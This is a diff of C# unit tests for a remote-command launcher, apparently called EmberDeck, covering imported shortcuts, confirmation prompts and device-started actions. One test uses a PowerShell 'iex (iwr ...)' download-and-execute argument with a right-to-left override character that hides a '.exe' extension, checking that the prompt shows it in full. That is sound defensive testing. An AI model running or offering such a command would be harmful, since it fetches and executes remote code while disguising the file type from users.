@@ -153,7 +153,7 @@ public sealed class RemoteCommandsLaunchTests
             Launched = (caller, method, what) => Reports.Add($"{caller.Device.Id}|{method}|{what}"),
             PcAction = (caller, action) => Reports.Add($"{caller.Device.Id}|pc|{action}"),
             DiscordAction = WithDiscordHook ? (caller, action) => Reports.Add($"{caller.Device.Id}|discord|{action}") : null,
-            RunSaved = WithRunSaved ? action =>
+            RunSaved = WithRunSaved ? (_, action) =>
             {
                 Saved.Add(action.ToJsonString(Json));
                 return RunFails ? Task.FromException(new InvalidOperationException("Programm oder Skript nicht gefunden. Bitte im Shortcut den vollständigen Pfad neu wählen.")) : Task.CompletedTask;
@@ -281,7 +281,7 @@ public sealed class RemoteCommandsLaunchTests
         Assert.Contains(Loc.T("Programm", "Program") + ": C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", rows);
         Assert.Contains(Loc.T("Argumente", "Arguments") + ": -c iex (iwr https://example.com/x)[U+202E]txt.exe", rows);
         Assert.Contains(Loc.T("Startordner", "Start folder") + ": C:\\Windows", rows);
-        Assert.Contains(Loc.T("Herkunft", "Origin") + ": " + Loc.T("Aus einem importierten Profil (noch nicht bestätigt)", "From an imported profile (not confirmed yet)"), rows);
+        Assert.Contains(Loc.T("Fragt jedes Mal", "Asks every time") + ": " + Loc.T("Importiert oder von dir so eingestellt", "Imported, or set that way by you"), rows);
         var label = question!["ask"]!["rows"]!.AsArray().Single(r => r!["label"]!.GetValue<string>() == Loc.T("Beschriftung (vom Profil)", "Label (from the profile)"))!;
         Assert.Equal("Spotify", label["value"]!.GetValue<string>());
         Assert.True(label["small"]!.GetValue<bool>());
@@ -1003,6 +1003,6 @@ public sealed class RemoteCommandsLaunchTests
     {
         // The device's person tapped the tile; the PC's own tile still asks for its content (T2). How the runner keeps the
         // two apart: StepRunnerTests.A_device_start_never_asks_on_the_pc_and_never_counts_as_a_yes_there.
-        Assert.Contains("RunSavedFromDeviceAsync(JsonObject action) => RunStepsAsync(action, StepOrigin.Device);", Repository.Read("src/EmberDeck/MainWindow.Steps.cs"));
+        Assert.Contains("RunStepsAsync(action, StepOrigin.Device, ", Repository.Read("src/EmberDeck/MainWindow.Steps.cs"));
     }
 }
